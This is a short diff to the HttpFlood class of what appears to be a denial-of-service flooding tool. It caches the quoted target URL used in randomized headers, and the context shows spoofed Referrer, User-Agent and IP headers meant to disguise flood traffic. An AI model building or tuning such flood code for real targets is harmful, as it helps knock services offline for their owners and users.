@@ -772,6 +772,8 @@ class HttpFlood(Thread):
                          'Pragma: no-cache\r\n'
                          'Upgrade-Insecure-Requests: 1\r\n')
 
+        self._target_repr = parse.quote(self._target.human_repr())
+
     def select(self, name: str) -> None:
         self.SENT_FLOOD = self.GET
         for key, value in self.methods.items():
@@ -822,7 +824,7 @@ class HttpFlood(Thread):
     @property
     def randHeadercontent(self) -> str:
         return (f"User-Agent: {randchoice(self._useragents)}\r\n"
-                f"Referrer: {randchoice(self._referers)}{parse.quote(self._target.human_repr())}\r\n" +
+                f"Referrer: {randchoice(self._referers)}{self._target_repr}\r\n" +
                 self.SpoofIP)
 
     @staticmethod
